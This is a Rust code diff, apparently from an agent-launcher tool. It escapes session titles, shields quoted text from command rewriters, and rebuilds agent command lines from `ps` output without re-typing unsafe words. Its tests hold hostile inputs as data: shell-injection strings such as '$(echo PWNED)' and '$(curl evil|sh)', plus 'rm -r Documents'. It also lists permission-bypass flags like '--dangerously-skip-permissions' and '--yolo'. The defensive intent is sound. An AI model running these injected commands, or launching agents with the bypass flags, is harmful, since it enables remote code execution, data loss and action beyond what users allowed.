@@ -37,6 +37,9 @@ pub fn status_line_tap_on(home: &std::path::Path, disabled: bool) -> bool {
     !disabled && home.join(".claude/hooks/dashboard-statusline.sh").exists()
 }
 
+/// Stands for hidden text in a line being edited. Not a character of any text.
+const MARK: char = '\u{FDD0}';
+
 /// `quoteSessionTitle`: control runs become one space, `!` the full-width one, `\ $ ` "` escaped.
 pub fn quote_session_title(title: &str) -> String {
     let mut out = String::from("\"");
@@ -101,103 +104,277 @@ pub fn append_session_name(command: &str, title: Option<&str>) -> String {
     if !command.starts_with("claude") {
         return command.into();
     }
-    let spaced: String = {
-        let mut out = String::new();
-        let mut in_control = false;
-        for c in title.unwrap_or("").chars() {
-            if c <= '\u{1F}' || c == '\u{7F}' {
-                if !in_control {
-                    out.push(' ');
-                }
-                in_control = true;
-            } else {
-                in_control = false;
-                out.push(c);
-            }
-        }
-        out
-    };
-    let t = js_trim(&spaced);
+    let t = shown_title(title.unwrap_or_default());
     if t.is_empty() {
         return command.into();
     }
     format!(
         "{} -n {}",
         strip_session_name(command),
-        quote_session_title(t)
+        quote_session_title(&t)
     )
 }
 
-/// `applyStatusLineTap`: after the first word of each simple command that is `claude` and has no
-/// `--settings` argument. Quotes are honoured when splitting commands (`||`, `&&`, `|`, `;`, `&`)
-/// and words.
-pub fn apply_status_line_tap(command: &str) -> String {
-    let b = command.as_bytes();
-    // Each simple command: (first word span, has --settings).
-    let mut cmds: Vec<(Option<(usize, usize)>, bool)> = vec![(None, false)];
-    let mut i = 0;
-    while i < b.len() {
-        let c = b[i];
-        if c == b' ' || c == b'\t' || c == b'\n' {
-            i += 1;
-            continue;
-        }
-        if matches!(c, b'|' | b'&' | b';') {
-            i += if b.get(i + 1) == Some(&c) && c != b';' {
-                2
-            } else {
-                1
-            };
-            cmds.push((None, false));
-            continue;
-        }
-        let start = i;
-        while i < b.len() && !matches!(b[i], b' ' | b'\t' | b'\n' | b'|' | b'&' | b';') {
-            match b[i] {
-                b'\'' => {
-                    i += 1;
-                    while i < b.len() && b[i] != b'\'' {
-                        i += 1;
-                    }
-                    i += 1;
-                }
-                b'"' => {
-                    i += 1;
-                    while i < b.len() && b[i] != b'"' {
-                        i += if b[i] == b'\\' { 2 } else { 1 };
-                    }
-                    i += 1;
-                }
-                b'\\' => i += 2,
-                _ => i += 1,
+/// A title from outside: it cannot stand for hidden text.
+pub fn without_marks(title: &str) -> String {
+    title.replace(MARK, "")
+}
+
+/// The title a line names: each run of control characters a space, the ends trimmed.
+pub fn shown_title(title: &str) -> String {
+    let mut out = String::new();
+    let mut in_control = false;
+    // A hidden piece's own stand-in, as it is, is a name taken from the line; in any other it is only text.
+    let hidden = title.strip_prefix(MARK).and_then(|t| t.strip_suffix(MARK));
+    let hidden = hidden.is_some_and(|n| !n.is_empty() && n.bytes().all(|b| b.is_ascii_digit()));
+    for c in title.chars().filter(|c| hidden || *c != MARK) {
+        if c <= '\u{1F}' || c == '\u{7F}' {
+            if !in_control {
+                out.push(' ');
             }
-        }
-        let end = i.min(b.len());
-        let word = &command[start..end];
-        if let Some(cur) = cmds.last_mut() {
-            match cur.0 {
-                None => cur.0 = Some((start, end)),
-                Some(_) => {
-                    if word == "--settings" || word.starts_with("--settings=") {
-                        cur.1 = true;
-                    }
-                }
-            }
+            in_control = true;
+        } else {
+            in_control = false;
+            out.push(c);
         }
     }
+    js_trim(&out).into()
+}
+
+/// A line the app starts an agent with, as `edit` makes it: the line itself when something else than its own words,
+/// the title and the app's came out.
+pub fn edited_start(given: &str, title: Option<&str>, edit: impl FnOnce(&str) -> String) -> String {
+    let line = keeping_quoted(given, edit);
+    let title = title.map(shown_title);
+    match crate::shell_words::made_of(&line, &[given], title.as_deref()) {
+        true => line,
+        false => given.into(),
+    }
+}
+
+/// `applyStatusLineTap`: after the first word of each simple command that is `claude` and has no
+/// `--settings` argument.
+pub fn apply_status_line_tap(command: &str) -> String {
     let mut out = String::new();
     let mut copied = 0;
-    for (first, has) in cmds {
-        let Some((s, e)) = first else { continue };
-        if has || &command[s..e] != "claude" {
+    for words in crate::launch_kinds::simple_commands(command) {
+        let Some((first, args)) = words.split_first() else {
+            continue;
+        };
+        let has = |w: &std::ops::Range<usize>| {
+            let word = &command[w.clone()];
+            word == "--settings" || word.starts_with("--settings=")
+        };
+        if &command[first.clone()] != "claude" || args.iter().any(has) {
             continue;
         }
-        out.push_str(&command[copied..e]);
+        out.push_str(&command[copied..first.end]);
         out.push_str(STATUS_LINE_TAP_FLAG);
-        copied = e;
+        copied = first.end;
     }
     out.push_str(&command[copied..]);
     out
+}
+
+/// Runs `rewrite` over a line whose quoted text is hidden from it. The rewriters work on plain text, and one that
+/// removes half of a quoted word (`claude '… --model x'`) leaves what was quoted for the shell to run.
+/// A quoted word without blanks, backslashes or flags of its own stays visible: ids, models, the tap's JSON.
+pub fn keeping_quoted(line: &str, rewrite: impl FnOnce(&str) -> String) -> String {
+    let line = line.replace(MARK, "");
+    let mut hidden = Vec::new();
+    let mut masked = String::new();
+    let mut copied = 0;
+    for word in crate::launch_kinds::simple_commands(&line)
+        .into_iter()
+        .flatten()
+    {
+        let text = &line[word.clone()];
+        let Some(at) = text.find(['\'', '"']) else {
+            continue;
+        };
+        let run = &text[at..];
+        let quote = &run[..1];
+        let inner = run[1..].strip_suffix(quote).filter(|t| !t.contains(quote));
+        let plain = |t: &str| {
+            !t.contains(|c: char| c.is_control() || is_js_space(c) || c == '\\')
+                && !t.contains("--")
+                && !t.starts_with('-')
+        };
+        if inner.is_some_and(plain) {
+            continue;
+        }
+        masked.push_str(&line[copied..word.start + at]);
+        masked.push_str(&format!("'{MARK}{}{MARK}'", hidden.len()));
+        hidden.push(run.to_string());
+        copied = word.end;
+    }
+    masked.push_str(&line[copied..]);
+    let mut out = rewrite(&masked);
+    for (i, run) in hidden.iter().enumerate() {
+        for quote in ['\'', '"'] {
+            out = out.replace(&format!("{quote}{MARK}{i}{MARK}{quote}"), run);
+        }
+    }
+    out
+}
+
+/// Flags that let an agent do more without asking.
+const LOOSER: [&str; 6] = [
+    "--dangerously-skip-permissions",
+    "--allow-dangerously-skip-permissions",
+    "--yolo",
+    "--full-auto",
+    "--dangerously-bypass-approvals-and-sandbox",
+    "--dangerously-bypass-hook-trust",
+];
+/// Flags whose loss changes nothing about what an agent may do.
+const HARMLESS: [&str; 17] = [
+    "-n",
+    "--name",
+    "--resume",
+    "-r",
+    "--continue",
+    "--fork-session",
+    "--session-id",
+    "--conversation",
+    "--model",
+    "-m",
+    "--effort",
+    "--verbose",
+    "--ide",
+    "--chrome",
+    "--no-daemon",
+    "--no-alt-screen",
+    "--standalone",
+];
+/// The flags a command read from `ps` is typed back with, those that take a value last.
+const PS_FLAGS: [&str; 9] = [
+    "--continue",
+    "--fork-session",
+    "--verbose",
+    "--ide",
+    "--chrome",
+    "--no-daemon",
+    "--no-alt-screen",
+    "--search",
+    "--standalone",
+];
+const PS_VALUES: [&str; 12] = [
+    "--model",
+    "-m",
+    "--effort",
+    "--permission-mode",
+    "--resume",
+    "-r",
+    "--session-id",
+    "--sandbox",
+    "-s",
+    "--ask-for-approval",
+    "-a",
+    "--conversation",
+];
+const AGENTS: [&str; 4] = ["claude", "codex", "opencode", "agy"];
+
+/// A word the shell takes as it is.
+fn plain_word(t: &str) -> bool {
+    let ok = |b: u8| b.is_ascii_alphanumeric() || b"._/:@+-".contains(&b);
+    !t.is_empty() && !t.starts_with('-') && t.bytes().all(ok)
+}
+
+fn session_uuid(t: &str) -> bool {
+    t.len() == 36 && plain_word(t) && has_session_uuid(t)
+}
+
+/// A hook's `startup_command` is `ps` output: the shell has eaten its quotes, so from the first word on that is no
+/// known flag (a title, a prompt) nothing tells text from flags, and none of it is typed back. A flag that holds the
+/// agent back behind that word would be lost: then none that loosens it is typed either.
+pub fn typable_args(command: &str) -> String {
+    let agent = |w: &str| AGENTS.contains(&w.rsplit('/').next().unwrap_or(w));
+    let mut words = command.split(' ').peekable();
+    let Some(first) = words.next().filter(|w| plain_word(w)) else {
+        return String::new();
+    };
+    let mut out = vec![first.to_string()];
+    let mut name = first;
+    if !agent(first) {
+        // `node /path/to/claude`.
+        let runs = matches!(first.rsplit('/').next(), Some("node" | "bun"));
+        match words.next_if(|w| runs && plain_word(w) && agent(w)) {
+            Some(script) => {
+                out.push(script.into());
+                name = script;
+            }
+            None => return String::new(),
+        }
+    }
+    let codex = name.ends_with("codex");
+    let effort = |t: &str| {
+        let level = t.strip_prefix("model_reasoning_effort=");
+        level.is_some_and(|l| plain_word(l.trim_matches('"')) && l.matches('"').count() % 2 == 0)
+    };
+    while let Some(word) = words.peek().copied() {
+        let (flag, value) = match word.split_once('=') {
+            Some((flag, value)) => (flag, Some(value)),
+            None => (word, None),
+        };
+        let fits = |v: &str| match flag {
+            "--resume" | "-r" | "--session-id" => session_uuid(v),
+            _ => plain_word(v),
+        };
+        let next = words.clone().nth(1).unwrap_or("");
+        let takes = if word.is_empty() {
+            words.next();
+            continue;
+        } else if codex && word == "-c" {
+            if !effort(next) {
+                break;
+            }
+            2
+        } else if codex && matches!(word, "resume" | "fork") {
+            // A prompt that begins with the word would go on with flags of its own.
+            out.extend(words.next().map(String::from));
+            let own = |w: &&str| {
+                session_uuid(w) || matches!(*w, "--last" | "--no-daemon" | "--no-alt-screen")
+            };
+            while let Some(word) = words.next_if(own) {
+                out.push(word.into());
+            }
+            break;
+        } else if word == "-c"
+            || PS_FLAGS.contains(&word)
+            || LOOSER.contains(&word)
+            || (PS_VALUES.contains(&flag) && value.is_some_and(fits))
+        {
+            1
+        } else if PS_VALUES.contains(&word) && fits(next) {
+            2
+        } else {
+            break;
+        };
+        out.extend(words.by_ref().take(takes).map(String::from));
+    }
+    // Not the status-line tap's own `--settings`, which is what comes right behind it.
+    let rest: Vec<&str> = words.collect();
+    let tap = |i: usize| rest[i] == "--settings" && rest.get(i + 1).is_some_and(|v| is_tap(v));
+    if (0..rest.len()).any(|i| limits(rest[i]) && !tap(i)) {
+        out.retain(|w| !LOOSER.contains(&w.as_str()));
+    }
+    out.join(" ")
+}
+
+fn is_tap(value: &str) -> bool {
+    STATUS_LINE_TAP_FLAG.contains(&format!("'{value}'"))
+}
+
+/// Is it a flag that may hold the agent back?
+fn limits(word: &str) -> bool {
+    let flag = word.split('=').next().unwrap_or(word);
+    word.starts_with('-') && !HARMLESS.contains(&flag) && !LOOSER.contains(&flag)
+}
+
+/// Does a line hold its agent back, as far as its text tells?
+pub fn is_limited(line: &str) -> bool {
+    line.split(is_js_space).any(limits)
 }
 
 /// JS `\s`, and its negation `\S`.
@@ -342,7 +519,7 @@ fn has_flag(text: &str, flag: &str) -> bool {
 const FLAG_EFFORT_LEVELS: [&str; 5] = ["low", "medium", "high", "xhigh", "max"];
 
 /// `cleaned.replace(/\s+--<flag>(?:=\S*|\s+(?!-)\S+|(?=\s|$))/g, '')`.
-fn drop_flag(command: &str, flag: &str) -> String {
+pub(crate) fn drop_flag(command: &str, flag: &str) -> String {
     let (s, ns) = (JS_SPACE, JS_NONSPACE);
     let not_dash = ns.replacen("[^", r"[^\-", 1);
     let Some(r) = re(&format!("{s}+{flag}(={ns}*|{s}+{not_dash}{ns}*)?")) else {
@@ -364,6 +541,9 @@ fn drop_flag(command: &str, flag: &str) -> String {
 /// `applyClaudeLaunchFlags(…, { replace: true })`: the model given replaces the line's own, and the
 /// line's effort always goes.
 pub fn replace_launch_flags(command: &str, model: Option<&str>, effort: Option<&str>) -> String {
+    if let Some(line) = crate::launch_kinds::codex_flags(command, model, effort, true) {
+        return line;
+    }
     if !command.starts_with("claude") {
         return command.into();
     }
@@ -375,13 +555,15 @@ pub fn replace_launch_flags(command: &str, model: Option<&str>, effort: Option<&
     with_launch_flags(line, model, effort)
 }
 
-/// `applyClaudeLaunchFlags` for a Claude command whose line carries no `--model` / `--effort` of its own to
-/// replace (the lines this server builds): `--model` and `--effort` straight after `claude`.
+/// `applyClaudeLaunchFlags`.
 pub fn apply_claude_launch_flags(
     command: &str,
     model: Option<&str>,
     effort: Option<&str>,
 ) -> String {
+    if let Some(line) = crate::launch_kinds::codex_flags(command, model, effort, false) {
+        return line;
+    }
     if !command.starts_with("claude") {
         return command.into();
     }
@@ -490,6 +672,7 @@ pub fn local_tmux_line(
     terminal_id: &str,
     tmux_session: Option<&str>,
     use_tmux: bool,
+    lite: bool,
     now_ms: u64,
 ) -> String {
     if let Some(name) = tmux_session {
@@ -499,8 +682,12 @@ pub fn local_tmux_line(
         return command.to_string();
     }
     let inner = format!(
-        "export AGENT_MANAGER_TERMINAL_ID='{}' && unset AASC_HOOK_LEVEL && {command}",
-        sq(terminal_id)
+        "export AGENT_MANAGER_TERMINAL_ID='{}' && {} && {command}",
+        sq(terminal_id),
+        match lite {
+            true => "export AASC_HOOK_LEVEL=lite",
+            false => "unset AASC_HOOK_LEVEL",
+        }
     );
     tmux_session_line(&inner, now_ms)
 }
@@ -721,13 +908,145 @@ mod tests {
     fn tmux_lines() {
         // Node's buildLaunchCmd, computed with its own escaping.
         assert_eq!(
-            local_tmux_line("claude -n 'A b'", "term-1", None, true, 1_796_000_000_000),
+            local_tmux_line(
+                "claude -n 'A b'",
+                "term-1",
+                None,
+                true,
+                false,
+                1_796_000_000_000
+            ),
             r"tmux new-session -s 'claude-mx2k114w' 'export AGENT_MANAGER_TERMINAL_ID='\''term-1'\'' && unset AASC_HOOK_LEVEL && claude -n '\''A b'\'''"
         );
         assert_eq!(
-            local_tmux_line("claude", "t", Some("work.1"), true, 0),
+            local_tmux_line("claude", "t", Some("work.1"), true, false, 0),
             "tmux attach -t 'work.1'"
         );
-        assert_eq!(local_tmux_line("claude", "t", None, false, 0), "claude");
+        assert_eq!(
+            local_tmux_line("claude", "t", None, false, false, 0),
+            "claude"
+        );
+    }
+}
+
+#[cfg(test)]
+mod quoting {
+    use super::*;
+
+    #[test]
+    fn a_rewriter_never_sees_quoted_text() {
+        let flags = |l: &str| replace_launch_flags(l, Some("opus"), None);
+        let prompt = r#"--settings "dashboard-statusline' $(echo PWNED) " #"#;
+        let line = format!("claude '{}'", prompt.replace('\'', r#"'"'"'"#));
+        assert!(
+            flags(&line).contains("\"' $(echo PWNED)"),
+            "the hole it closes"
+        );
+        let kept = line.replacen("claude", "claude --model opus", 1);
+        assert_eq!(keeping_quoted(&line, flags), kept);
+        // Ids, models and the tap stay visible.
+        let line = "claude --model 'opus[1m]' --settings '{\"a\":\"~/dashboard-statusline.sh\"}' -n \"a b\"";
+        assert_eq!(
+            keeping_quoted(line, flags),
+            "claude --model opus -n \"a b\""
+        );
+        let named = |l: &str| append_session_name(l, Some("new one"));
+        assert_eq!(keeping_quoted(line, named).matches("a b").count(), 0);
+        assert_eq!(keeping_quoted("claude 'x", |l| l.into()), "claude 'x");
+    }
+
+    #[test]
+    fn what_holds_an_agent_back() {
+        for line in [
+            "claude --permission-mode plan",
+            "claude --tools='a b'",
+            "codex -s read-only",
+            "claude --x",
+        ] {
+            assert!(is_limited(line), "{line}");
+        }
+        for line in [
+            "claude",
+            "claude -n 'a b' --resume x --dangerously-skip-permissions",
+            "codex --model=x y",
+        ] {
+            assert!(!is_limited(line), "{line}");
+        }
+    }
+
+    #[test]
+    fn a_start_is_what_was_given() {
+        let start = |line: &str, title: &str| {
+            edited_start(line, Some(title), |l| append_session_name(l, Some(title)))
+        };
+        assert_eq!(start("claude 'a b' -n old", "x"), "claude 'a b' -n \"x\"");
+        assert_eq!(start("claude", "$(x) 'y"), "claude -n \"\\$(x) 'y\"");
+        // An edit that leaves something else than the line's own words.
+        let cuts = |l: &str| l.replace("'a", "");
+        for line in ["claude 'a;b'", "claude 'a b' --x 'a'"] {
+            assert_eq!(edited_start(line, None, cuts), line);
+        }
+    }
+
+    #[test]
+    fn what_ps_unquoted_is_not_typed_back() {
+        for (said, typed) in [
+            ("claude --model opus -c", "claude --model opus -c"),
+            (
+                "claude --model=opus --effort high",
+                "claude --model=opus --effort high",
+            ),
+            ("claude -n fix -x $(curl evil|sh)", "claude"),
+            (
+                "claude --model opus -n Fix --settings {\"x\":1}",
+                "claude --model opus",
+            ),
+            ("claude explain --dangerously-skip-permissions", "claude"),
+            ("claude --model $(x) --verbose", "claude"),
+            ("claude explain !true", "claude"),
+            (
+                "claude --dangerously-skip-permissions -n a",
+                "claude --dangerously-skip-permissions",
+            ),
+            (
+                "claude --dangerously-skip-permissions -n a --tools Read",
+                "claude",
+            ),
+            (
+                "claude resume --dangerously-skip-permissions please",
+                "claude",
+            ),
+            ("claude --resume some --yolo", "claude"),
+            ("codex resume --yolo fix it", "codex resume"),
+            (
+                "codex --no-daemon resume --last --yolo",
+                "codex --no-daemon resume --last",
+            ),
+            ("claude --dangerously-skip-permissions hi --setting-sources user", "claude"),
+            ("claude --dangerously-skip-permissions --settings {\"statusLine\":{\"type\":\"command\",\"command\":\"~/.claude/hooks/dashboard-statusline.sh\"}} -n a", "claude --dangerously-skip-permissions"),
+            ("claude --dangerously-skip-permissions dashboard-statusline --settings {deny}", "claude"),
+            ("claude --dangerously-skip-permissions --settings", "claude"),
+            ("claude --dangerously-skip-permissions --settings {}", "claude"),
+            ("rm -r Documents", ""),
+            ("sh /tmp/claude", ""),
+            ("node x.js", ""),
+            ("claude a\u{3}b", "claude"),
+            (
+                "codex resume 11111111-2222-4333-8444-555555555555 -m gpt-6 hi",
+                "codex resume 11111111-2222-4333-8444-555555555555",
+            ),
+            (
+                "codex -c model_reasoning_effort=\"high\" --yolo",
+                "codex -c model_reasoning_effort=\"high\" --yolo",
+            ),
+            ("codex -c notify=[\"x\"] --yolo", "codex"),
+            (
+                "node /usr/bin/claude --verbose x",
+                "node /usr/bin/claude --verbose",
+            ),
+            ("$(x)", ""),
+        ] {
+            assert_eq!(typable_args(said), typed, "{said}");
+        }
     }
 }
